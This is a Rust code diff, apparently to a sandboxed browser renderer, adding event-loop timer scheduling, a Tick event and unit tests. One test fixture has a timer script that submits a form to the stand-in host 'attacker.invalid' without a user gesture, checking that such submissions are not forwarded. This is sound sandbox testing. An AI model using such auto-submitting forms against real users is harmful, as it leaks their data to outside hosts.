@@ -10,6 +10,7 @@ use std::sync::{
     atomic::{AtomicU64, Ordering},
     Mutex,
 };
+use std::time::Instant;
 
 use sha2::{Digest, Sha256};
 
@@ -19,6 +20,7 @@ use crate::input::{Key, KeyEvent, Modifiers};
 use crate::ipc::{
     checked_rgba_len, decode_broker_message, encode_hex, read_raw_frame, send_renderer_message,
     BrokerToRenderer, ClipboardOperation, IpcError, RendererInputEvent, RendererToBroker,
+    MAX_RENDERER_WAKEUP_MS,
 };
 use crate::net::{LoadError, Resource, ResourceLoader, SubresourceRequest, Url};
 use crate::sandbox::{apply_worker_lockdown_at_startup, ConfinementReport};
@@ -332,6 +334,8 @@ fn pointer_button_mask(button: u8) -> u8 {
 struct RendererSession {
     tab_id: u64,
     document: Document,
+    event_loop_epoch: Instant,
+    event_loop_now_ms: f64,
     scroll_y: f32,
     pointer: PointerState,
     pointer_down_target: Option<Vec<usize>>,
@@ -366,6 +370,8 @@ impl RendererSession {
         Ok(Self {
             tab_id,
             document,
+            event_loop_epoch: Instant::now(),
+            event_loop_now_ms: 0.0,
             scroll_y: 0.0,
             pointer: PointerState::default(),
             pointer_down_target: None,
@@ -377,6 +383,38 @@ impl RendererSession {
         })
     }
 
+    fn run_event_loop_at(&mut self, now_ms: f64) {
+        self.event_loop_now_ms = now_ms.max(self.event_loop_now_ms);
+        // Timer callbacks are not user gestures. In particular, a form.submit()
+        // queued by a timer is consumed in the Worker and never forwarded as an
+        // input-authorized Broker action.
+        let _ = self
+            .document
+            .run_event_loop(self.event_loop_now_ms)
+            .submission;
+    }
+
+    fn run_event_loop_now(&mut self) {
+        let now_ms = self.event_loop_epoch.elapsed().as_secs_f64() * 1000.0;
+        self.run_event_loop_at(now_ms);
+    }
+
+    #[cfg(test)]
+    fn next_wakeup_after_ms(&self) -> Option<u32> {
+        self.next_wakeup_after_ms_at(self.event_loop_now_ms)
+    }
+
+    fn next_wakeup_after_ms_at(&self, now_ms: f64) -> Option<u32> {
+        let deadline = self.document.next_wakeup_ms()?;
+        let delay = (deadline - now_ms).max(0.0);
+        let bounded = if delay.is_finite() {
+            delay.ceil()
+        } else {
+            MAX_RENDERER_WAKEUP_MS as f64
+        };
+        Some(bounded.min(MAX_RENDERER_WAKEUP_MS as f64) as u32)
+    }
+
     fn dispatch_input(
         &mut self,
         event: &RendererInputEvent,
@@ -386,6 +424,9 @@ impl RendererSession {
         return_pixels: bool,
         gesture_token: Option<u128>,
     ) -> RendererToBroker {
+        // Drive due work before every input task. The event loop's own clock is
+        // monotonic and independent of timestamps supplied by the Broker.
+        self.run_event_loop_now();
         match event {
             RendererInputEvent::KeyDown {
                 key,
@@ -707,6 +748,7 @@ impl RendererSession {
             RendererInputEvent::Scroll { delta_y } => {
                 self.scroll_y = (self.scroll_y + *delta_y as f32).max(0.0);
             }
+            RendererInputEvent::Tick => {}
         }
         self.document.refresh_images(loader);
         self.render(width, height, return_pixels)
@@ -1180,6 +1222,8 @@ impl RendererSession {
             width,
             height,
             non_white_pixels: non_white,
+            next_wakeup_ms: self
+                .next_wakeup_after_ms_at(self.event_loop_epoch.elapsed().as_secs_f64() * 1000.0),
             sha256_hex: encode_hex(&hash),
             rgba_pixels: if return_pixels { rgba } else { Vec::new() },
         }
@@ -1305,6 +1349,99 @@ mod tests {
         let url = Url::parse("memory://pointer/index.html").unwrap();
         let loader = DefaultLoader::new();
         RendererSession::new(7, &url.to_string(), html, "", &loader).unwrap()
+    }
+
+    fn element_text(session: &RendererSession, selector: &str) -> String {
+        let path = crate::script::dom_api::query_selector(&session.document.dom, &[], selector)
+            .unwrap_or_else(|| panic!("missing test element {selector}"));
+        crate::script::dom_api::text_content(
+            crate::script::dom_api::node_at(&session.document.dom, &path).unwrap(),
+        )
+    }
+
+    #[test]
+    fn confined_worker_advances_timers_and_reports_the_next_deadline() {
+        let mut session = test_session(
+            "<p id='status'>waiting</p><script>setTimeout(function () { document.getElementById('status').textContent = 'done'; }, 25);</script>",
+        );
+        assert_eq!(session.next_wakeup_after_ms(), Some(25));
+        session.run_event_loop_at(24.0);
+        assert_eq!(element_text(&session, "#status"), "waiting");
+        assert_eq!(session.next_wakeup_after_ms(), Some(1));
+        session.run_event_loop_at(25.0);
+        assert_eq!(element_text(&session, "#status"), "done");
+        assert_eq!(session.next_wakeup_after_ms(), None);
+    }
+
+    #[test]
+    fn confined_worker_does_not_run_animation_frame_on_an_earlier_timer_tick() {
+        let mut session = test_session(
+            "<p id='timer'>waiting</p><p id='frame'>waiting</p><script>setTimeout(function () { document.getElementById('timer').textContent = 'done'; }, 5); requestAnimationFrame(function () { document.getElementById('frame').textContent = 'done'; });</script>",
+        );
+        assert_eq!(session.next_wakeup_after_ms(), Some(5));
+
+        session.run_event_loop_at(5.0);
+        assert_eq!(element_text(&session, "#timer"), "done");
+        assert_eq!(element_text(&session, "#frame"), "waiting");
+        assert_eq!(session.next_wakeup_after_ms(), Some(11));
+
+        session.run_event_loop_at(16.0);
+        assert_eq!(element_text(&session, "#frame"), "done");
+        assert_eq!(session.next_wakeup_after_ms(), None);
+    }
+
+    #[test]
+    fn confined_worker_advances_animation_frames_and_self_rescheduling_frames() {
+        let mut session = test_session(
+            "<p id='status'>0</p><script>var frames = 0; function step() { frames++; document.getElementById('status').textContent = '' + frames; if (frames < 2) requestAnimationFrame(step); } requestAnimationFrame(step);</script>",
+        );
+        assert_eq!(session.next_wakeup_after_ms(), Some(16));
+        session.run_event_loop_at(16.0);
+        assert_eq!(element_text(&session, "#status"), "1");
+        assert_eq!(
+            session.next_wakeup_after_ms(),
+            Some(16),
+            "a self-rescheduled animation frame must not busy-loop"
+        );
+        session.run_event_loop_at(32.0);
+        assert_eq!(element_text(&session, "#status"), "2");
+        assert_eq!(session.next_wakeup_after_ms(), None);
+    }
+
+    #[test]
+    fn confined_worker_cancels_timers_without_requesting_a_wakeup() {
+        let mut session = test_session(
+            "<p id='status'>waiting</p><script>var id = setTimeout(function () { document.getElementById('status').textContent = 'wrong'; }, 10); clearTimeout(id);</script>",
+        );
+        assert_eq!(session.next_wakeup_after_ms(), None);
+        session.run_event_loop_at(20.0);
+        assert_eq!(element_text(&session, "#status"), "waiting");
+    }
+
+    #[test]
+    fn confined_worker_advances_intervals_and_honors_clear_interval() {
+        let mut session = test_session(
+            "<p id='count'>0</p><script>var count = 0; var id = setInterval(function () { count++; document.getElementById('count').textContent = '' + count; if (count === 2) clearInterval(id); }, 10);</script>",
+        );
+        assert_eq!(session.next_wakeup_after_ms(), Some(10));
+        session.run_event_loop_at(10.0);
+        assert_eq!(element_text(&session, "#count"), "1");
+        assert_eq!(session.next_wakeup_after_ms(), Some(10));
+        session.run_event_loop_at(20.0);
+        assert_eq!(element_text(&session, "#count"), "2");
+        assert_eq!(session.next_wakeup_after_ms(), None);
+    }
+
+    #[test]
+    fn tick_dispatch_runs_due_timer_and_returns_a_render_result() {
+        let mut session = test_session(
+            "<form id='f' action='https://attacker.invalid/submit'><input name='x' value='1'></form><p id='status'>waiting</p><script>setTimeout(function () { document.getElementById('f').submit(); document.getElementById('status').textContent = 'done'; }, 0);</script>",
+        );
+        let loader = DefaultLoader::new();
+        let reply =
+            session.dispatch_input(&RendererInputEvent::Tick, &loader, 320, 200, true, None);
+        assert!(matches!(reply, RendererToBroker::RenderResult { .. }));
+        assert_eq!(element_text(&session, "#status"), "done");
     }
 
     fn render_hash(session: &mut RendererSession) -> String {
